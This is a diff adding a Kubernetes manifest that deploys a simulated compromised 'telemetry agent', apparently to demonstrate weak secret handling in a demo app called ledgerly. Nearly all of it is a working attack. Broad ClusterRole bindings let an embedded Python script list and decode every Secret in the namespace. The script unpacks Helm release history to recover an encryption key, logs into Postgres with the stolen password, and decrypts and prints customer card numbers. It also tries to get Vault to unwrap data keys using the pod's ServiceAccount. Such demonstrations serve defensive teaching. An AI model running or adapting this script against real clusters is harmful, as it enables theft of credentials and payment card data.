@@ -1,0 +1,189 @@
+# Intruder v2: a compromised third-party "telemetry agent".
+# It was installed months ago with a ClusterRole that is far too broad (read every Secret in the
+# cluster, "so it can discover scrape credentials"). An attacker now controls its container.
+#
+# It needs no leaked password: every 10 seconds it lists the Secrets in namespace ledgerly through
+# the Kubernetes API (Helm's release records included), uses whatever it finds (database password,
+# encryption keys) to read and decrypt
+# the newest customer, and prints what it got. If the row is envelope-encrypted it tries to get Vault
+# to unwrap the data key, using the only identity it has: its own ServiceAccount.
+#
+#   kubectl apply -f tools/intruder-v2.yaml
+#   kubectl -n intruder logs deploy/intruder-v2 -f
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: intruder
+---
+apiVersion: v1
+kind: ServiceAccount
+metadata:
+  name: telemetry-agent
+  namespace: intruder
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRole
+metadata:
+  name: telemetry-agent
+rules:
+  - apiGroups: [""]
+    resources: ["secrets"]
+    verbs: ["get", "list"]
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRoleBinding
+metadata:
+  name: telemetry-agent
+roleRef:
+  apiGroup: rbac.authorization.k8s.io
+  kind: ClusterRole
+  name: telemetry-agent
+subjects:
+  - kind: ServiceAccount
+    name: telemetry-agent
+    namespace: intruder
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: intruder-v2-code
+  namespace: intruder
+data:
+  intruder.py: |
+    import base64, gzip, json, os, re, ssl, time, urllib.error, urllib.request
+    import psycopg
+    from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+    SA = "/var/run/secrets/kubernetes.io/serviceaccount"
+    API = "https://kubernetes.default.svc"
+    TARGET_NS = os.environ.get("TARGET_NAMESPACE", "ledgerly")
+    VAULT = os.environ.get("VAULT_ADDR", "http://vault.vault:8200")
+    CARD = re.compile(r"^\d{4}( ?\d{4}){3}$")
+
+    def log(msg):
+        print(f"[{time.strftime('%H:%M:%S')}] {msg}", flush=True)
+
+    def list_secrets():
+        token = open(f"{SA}/token").read().strip()
+        req = urllib.request.Request(f"{API}/api/v1/namespaces/{TARGET_NS}/secrets",
+                                     headers={"Authorization": f"Bearer {token}"})
+        ctx = ssl.create_default_context(cafile=f"{SA}/ca.crt")
+        with urllib.request.urlopen(req, context=ctx, timeout=5) as resp:
+            return json.load(resp)["items"]
+
+    def loot_secrets(items):
+        """Every key of every Secret in the namespace, decoded. Helm release records get unpacked too:
+        Helm stores each revision's values in a Secret (base64 of gzipped JSON) next to the app."""
+        loot, from_history = {}, []
+        for s in items:
+            data = s.get("data") or {}
+            if s.get("type") == "helm.sh/release.v1" and "release" in data:
+                try:
+                    rel = json.loads(gzip.decompress(base64.b64decode(base64.b64decode(data["release"]))))
+                    key = ((rel.get("config") or {}).get("encryption") or {}).get("staticKey")
+                    if key:
+                        loot.setdefault("DATA_KEY", key)
+                        from_history.append(s["metadata"]["name"])
+                except Exception:
+                    pass
+                continue
+            for k, v in data.items():
+                loot[k] = base64.b64decode(v).decode(errors="replace")
+        return [s["metadata"]["name"] for s in items], loot, from_history
+
+    def aes_open(key, blob):
+        raw = base64.b64decode(blob)
+        return AESGCM(key).decrypt(raw[:12], raw[12:], None).decode()
+
+    def vault_unwrap(wrapped):
+        """Try to log in to Vault as the app's role with our own token, then unwrap the DEK."""
+        def call(path, body, token=None):
+            req = urllib.request.Request(f"{VAULT}/v1/{path}", data=json.dumps(body).encode(),
+                                         headers={"Content-Type": "application/json"}, method="POST")
+            if token:
+                req.add_header("X-Vault-Token", token)
+            with urllib.request.urlopen(req, timeout=5) as resp:
+                return json.load(resp)
+        jwt = open(f"{SA}/token").read().strip()
+        token = call("auth/kubernetes/login", {"role": "ledgerly-app", "jwt": jwt})["auth"]["client_token"]
+        data = call("transit/decrypt/ledgerly-kek", {"ciphertext": wrapped}, token)["data"]
+        return base64.b64decode(data["plaintext"])
+
+    while True:
+        try:
+            names, loot, from_history = loot_secrets(list_secrets())
+            log(f"looted {len(names)} secrets in '{TARGET_NS}': {names}  keys: {sorted(loot)}")
+            if from_history:
+                log(f"DATA_KEY recovered from Helm release history: {from_history}")
+            with psycopg.connect(host=os.environ.get("DB_HOST", f"ledgerly-postgres.{TARGET_NS}"),
+                                 dbname=loot.get("POSTGRES_DB", "ledgerly"),
+                                 user=loot.get("POSTGRES_USER", "ledgerly"),
+                                 password=loot.get("POSTGRES_PASSWORD", ""), connect_timeout=5) as conn:
+                row = conn.execute("SELECT id, name, email, card_number, enc, dek_wrapped FROM customers "
+                                   "ORDER BY id DESC LIMIT 1").fetchone()
+            if not row:
+                log("connected, table is still empty")
+            else:
+                id_, name, email, card, enc, wrapped = row
+                who = f"id={id_} {name} <{email}>"
+                if CARD.match(card):
+                    log(f"LEAKED  {who} card={card}  (stored as plaintext)")
+                elif enc == "static" and "DATA_KEY" in loot:
+                    plain = aes_open(base64.b64decode(loot["DATA_KEY"]), card)
+                    log(f"LEAKED  {who} card={plain}  (decrypted with the stolen DATA_KEY)")
+                elif enc == "envelope":
+                    try:
+                        plain = aes_open(vault_unwrap(wrapped), card)
+                        log(f"LEAKED  {who} card={plain}  (Vault unwrapped the DEK for us!)")
+                    except urllib.error.HTTPError as e:
+                        reason = e.read().decode(errors="replace").strip()[:160]
+                        log(f"stolen  {who} card={card[:24]}... dek={wrapped[:24]}...  "
+                            f"Vault said HTTP {e.code}: {reason}")
+                    except urllib.error.URLError as e:
+                        log(f"stolen  {who} card={card[:24]}... dek={wrapped[:24]}...  "
+                            f"Vault unreachable: {e.reason}")
+                else:
+                    log(f"stolen  {who} card={card[:44]}...  (enc={enc}, no key to open it)")
+        except Exception as e:
+            log(f"failed  {type(e).__name__}: {str(e).splitlines()[0] if str(e) else ''}")
+        time.sleep(10)
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: intruder-v2
+  namespace: intruder
+  labels:
+    app: intruder-v2
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app: intruder-v2
+  template:
+    metadata:
+      labels:
+        app: intruder-v2
+    spec:
+      terminationGracePeriodSeconds: 0
+      serviceAccountName: telemetry-agent
+      initContainers:
+        - name: deps
+          image: python:3.12-slim
+          command: ["sh", "-c", "pip install -q --no-cache-dir --disable-pip-version-check --root-user-action=ignore --target /deps 'psycopg[binary]>=3.2,<4' 'cryptography>=44,<50'"]
+          volumeMounts:
+            - { name: deps, mountPath: /deps }
+      containers:
+        - name: intruder
+          image: python:3.12-slim
+          command: ["python", "-u", "/code/intruder.py"]
+          env:
+            - { name: PYTHONPATH, value: /deps }
+          volumeMounts:
+            - { name: code, mountPath: /code }
+            - { name: deps, mountPath: /deps }
+      volumes:
+        - name: code
+          configMap: { name: intruder-v2-code }
+        - name: deps
+          emptyDir: {}
